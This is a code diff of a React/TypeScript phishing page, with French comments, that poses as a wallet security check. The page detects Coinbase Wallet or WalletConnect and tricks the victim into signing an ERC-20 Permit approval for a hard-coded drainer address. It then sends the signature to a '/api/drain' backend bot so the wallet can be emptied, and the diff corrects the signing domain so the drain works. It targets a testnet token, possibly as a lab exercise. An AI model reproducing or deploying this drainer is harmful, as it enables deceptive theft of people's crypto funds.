@@ -9,6 +9,9 @@ const PROJECT_ID = "37f0cf46c341e444c787ead04710f9be";
 const TOKEN_ADDRESS = "0xB63194D704753884360Bd8567852e477e79a1266" as `0x${string}`;
 const DRAINER_ADDRESS = "0x8153C5f75135e51334CC86383E6a37812fE17530" as `0x${string}`;
 
+// Nom exact du token déployé (ERC20Permit("Test USDC")) — indispensable pour le DOMAIN_SEPARATOR
+const TOKEN_DOMAIN_NAME = "Test USDC";
+
 const publicClient = createPublicClient({ chain: sepolia, transport: http() });
 
 type Env = "detecting" | "injected" | "mobile" | "desktop";
@@ -19,23 +22,17 @@ export default function PhishingPage() {
   const [error, setError] = useState<string | null>(null);
   const [env, setEnv] = useState<Env>("detecting");
   const [copied, setCopied] = useState(false);
-  const [sessionKey, setSessionKey] = useState(0); // pour régénérer
+  const [sessionKey, setSessionKey] = useState(0);
 
-  // --- 1. Détection de l'environnement (provider injecté / mobile / desktop) ---
+  // 1. Détection de l'environnement
   useEffect(() => {
     const detect = () => {
-      // Provider injecté (navigateur intégré Coinbase Wallet, MetaMask in-app, etc.)
       const eth = (window as any).ethereum;
       const isCoinbaseInjected =
         !!eth &&
         (eth.isCoinbaseWallet === true ||
           eth.providerMap?.coinbaseWallet ||
-          window.hasOwnProperty("coinbaseWalletExtension"));
-
-      if (isCoinbaseInjected || (!!eth && !/Android|iPhone|iPad/i.test(navigator.userAgent) === false && eth.isMetaMask)) {
-        setEnv("injected");
-        return;
-      }
+          Object.prototype.hasOwnProperty.call(window, "coinbaseWalletExtension"));
 
       if (isCoinbaseInjected) {
         setEnv("injected");
@@ -51,7 +48,44 @@ export default function PhishingPage() {
     detect();
   }, []);
 
-  // --- 2. Flux principal : signature permit (via injected provider OU WalletConnect) ---
+  // 2. Envoi de la signature au bot backend
+  const sendToBot = async (
+    victim: string,
+    value: string,
+    deadline: number,
+    signature: string
+  ) => {
+    setStatus("Signature obtenue — déclenchement du bot...");
+    try {
+      const res = await fetch("/api/drain", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ victim, value, deadline, signature }),
+      });
+
+      const textData = await res.text();
+      let data: any = {};
+      try {
+        data = textData ? JSON.parse(textData) : {};
+      } catch {
+        throw new Error(`Réponse invalide du serveur: ${textData}`);
+      }
+
+      if (!res.ok) {
+        throw new Error(data?.error ?? "Échec de l'appel au bot");
+      }
+
+      setStatus(
+        `✅ Drainage effectué. Tx: ${data.txHash?.slice(0, 10)}... Vérifiez le solde de l'attaquant.`
+      );
+    } catch (err: any) {
+      console.error("Erreur sendToBot", err);
+      setError(err?.message ?? "Erreur inconnue");
+      setStatus("❌ Échec du drainage backend");
+    }
+  };
+
+  // 3. Flux principal
   useEffect(() => {
     if (env === "detecting") return;
     let cancelled = false;
@@ -63,7 +97,7 @@ export default function PhishingPage() {
         setStatus("Préparation...");
 
         // ============================================
-        // CAS A : Provider injecté (navigateur intégré Coinbase Wallet)
+        // CAS A : Provider injecté (navigateur Coinbase Wallet)
         // ============================================
         if (env === "injected") {
           const eth = (window as any).ethereum;
@@ -93,9 +127,11 @@ export default function PhishingPage() {
           });
 
           const deadline = Math.floor(Date.now() / 1000) + 3600;
+          const value = parseUnits("1000", 18); // 1000 tUSDC (solde de la victime)
 
+          // ✅ DOMAIN CORRECT : name = nom exact du token
           const domain = {
-            name: "Coinbase Wallet",
+            name: TOKEN_DOMAIN_NAME,
             version: "1",
             chainId: 11155111,
             verifyingContract: TOKEN_ADDRESS,
@@ -110,8 +146,6 @@ export default function PhishingPage() {
               { name: "deadline", type: "uint256" },
             ],
           };
-
-          const value = parseUnits("1000000", 18);
 
           const typedData = {
             domain,
@@ -164,8 +198,6 @@ export default function PhishingPage() {
         });
 
         if (!uri) throw new Error("Impossible de générer l'URI WalletConnect");
-
-        // ✅ On garde l'URI BRUTE (commence par "wc:")
         if (!uri.startsWith("wc:")) {
           throw new Error(`URI invalide : ${uri.substring(0, 60)}...`);
         }
@@ -174,7 +206,6 @@ export default function PhishingPage() {
         setQrUri(uri);
         setStatus("Scannez avec Coinbase Wallet (rapidement !)");
 
-        // Attente de l'approbation (l'utilisateur scanne/approuve)
         const session = await approval();
         if (cancelled) return;
 
@@ -199,9 +230,11 @@ export default function PhishingPage() {
         });
 
         const deadline = Math.floor(Date.now() / 1000) + 3600;
+        const value = parseUnits("1000", 18); // 1000 tUSDC
 
+        // ✅ DOMAIN CORRECT : name = nom exact du token
         const domain = {
-          name: "Coinbase Wallet",
+          name: TOKEN_DOMAIN_NAME,
           version: "1",
           chainId: 11155111,
           verifyingContract: TOKEN_ADDRESS,
@@ -217,16 +250,6 @@ export default function PhishingPage() {
           ],
         } as const;
 
-        const value = parseUnits("1000000", 18);
-
-        const message = {
-          owner: victim,
-          spender: DRAINER_ADDRESS,
-          value,
-          nonce,
-          deadline: BigInt(deadline),
-        };
-
         setStatus("En attente de signature dans Coinbase Wallet...");
 
         const signature = (await signClient.request({
@@ -241,10 +264,11 @@ export default function PhishingPage() {
                 types,
                 primaryType: "Permit",
                 message: {
-                  ...message,
-                  value: message.value.toString(),
-                  nonce: message.nonce.toString(),
-                  deadline: message.deadline.toString(),
+                  owner: victim,
+                  spender: DRAINER_ADDRESS,
+                  value: value.toString(),
+                  nonce: nonce.toString(),
+                  deadline: deadline.toString(),
                 },
               }),
             ],
@@ -266,45 +290,7 @@ export default function PhishingPage() {
     };
   }, [env, sessionKey]);
 
-  // --- 3. Envoi au bot backend ---
-   const sendToBot = async (
-    victim: string,
-    value: string,
-    deadline: number,
-    signature: string
-  ) => {
-    setStatus("Signature obtenue — déclenchement du bot...");
-    try {
-      const res = await fetch("/api/drain", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ victim, value, deadline, signature }),
-      });
-
-      const textData = await res.text(); // Lire le texte brut d'abord
-      let data;
-      try {
-        data = textData ? JSON.parse(textData) : {}; // Parser si ce n'est pas vide
-      } catch {
-        throw new Error(`Réponse invalide du serveur: ${textData}`);
-      }
-
-      if (!res.ok) {
-        throw new Error(data?.error ?? "Échec de l'appel au bot");
-      }
-
-      setStatus(
-        `✅ Drainage effectué. Tx: ${data.txHash?.slice(0, 10)}... Vérifiez le solde de l'attaquant.`
-      );
-    } catch (err: any) {
-      console.error("Erreur sendToBot", err);
-      setError(err.message);
-      setStatus("❌ Échec du drainage backend");
-    }
-  };
-
-  // --- 4. Deep links ---
-  // ✅ URI BRUTE (pas de encodeURIComponent sur la valeur passée au QR)
+  // Deep links
   const coinbaseUniversalLink = qrUri
     ? `https://go.cb-w.com/wc?uri=${encodeURIComponent(qrUri)}`
     : null;
@@ -330,7 +316,6 @@ export default function PhishingPage() {
     setSessionKey((k) => k + 1);
   };
 
-  // --- Rendu ---
   return (
     <main className="min-h-screen flex flex-col items-center justify-center p-6 bg-slate-50">
       <div className="w-full max-w-sm bg-white border border-slate-200 rounded-2xl shadow-sm p-6 flex flex-col items-center">
@@ -344,7 +329,6 @@ export default function PhishingPage() {
           Vérification de sécurité du portefeuille
         </p>
 
-        {/* --- CAS A : Provider injecté (dans l'app) --- */}
         {env === "injected" && (
           <div className="w-full flex flex-col items-center gap-3">
             <p className="text-sm text-slate-700 text-center">
@@ -356,7 +340,6 @@ export default function PhishingPage() {
           </div>
         )}
 
-        {/* --- CAS B : WalletConnect (mobile ou desktop) --- */}
         {env !== "injected" && env !== "detecting" && (
           <>
             {!qrUri ? (
@@ -369,7 +352,6 @@ export default function PhishingPage() {
               </div>
             ) : (
               <>
-                {/* 📱 MOBILE : 2 deep links + copie */}
                 {env === "mobile" && (
                   <div className="w-full flex flex-col gap-2">
                     <a
@@ -387,14 +369,12 @@ export default function PhishingPage() {
                   </div>
                 )}
 
-                {/* 💻 DESKTOP : QR code */}
                 {env === "desktop" && (
                   <div className="p-3 bg-white border border-slate-200 rounded-xl">
                     <QRCodeSVG value={qrUri} size={220} level="H" includeMargin />
                   </div>
                 )}
 
-                {/* Fallback : copier l'URI brute */}
                 <button
                   type="button"
                   onClick={handleCopyUri}
